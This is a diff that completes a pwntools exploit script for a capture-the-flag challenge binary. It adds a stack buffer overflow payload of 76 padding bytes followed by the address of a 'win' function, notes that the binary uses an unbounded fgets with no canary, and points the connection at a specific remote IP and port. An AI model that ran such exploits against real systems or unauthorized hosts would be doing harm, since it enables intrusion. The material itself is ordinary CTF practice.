@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 from pwn import *
 
-exe = ELF("./feed-me-the-stack")
+exe = ELF("./gimme-the-flag")
 context.binary = exe
 
 # Usage examples:
@@ -16,7 +16,7 @@ def conn():
         if args.GDB:
             gdb.attach(r, gdbscript=gdbscript)
     else:
-        r = remote("addr", 1337)
+        r = remote("194.164.148.36", 13371)
     return r
 
 
@@ -47,13 +47,13 @@ def main():
     io = conn()
 
     # ────── exploit starts here ──────
-    # sla(b'choice: ', b'1')
-    # ru(b'leak = ')
-    # leak = int(rl().strip(), 16)
-    # payload = flat(...)
-    # sl(payload)
-
-    payload = b"A" * 72
+    # vuln(): char name[64]; fgets(name, 200, stdin); no canary check.
+    # offset name -> saved return address = 76 (confirmed via cyclic/coredump)
+    offset = 76
+    payload = flat(
+        b"A" * offset,
+        exe.symbols["win"],
+    )
     sla(b":", payload)
 
     io.interactive()
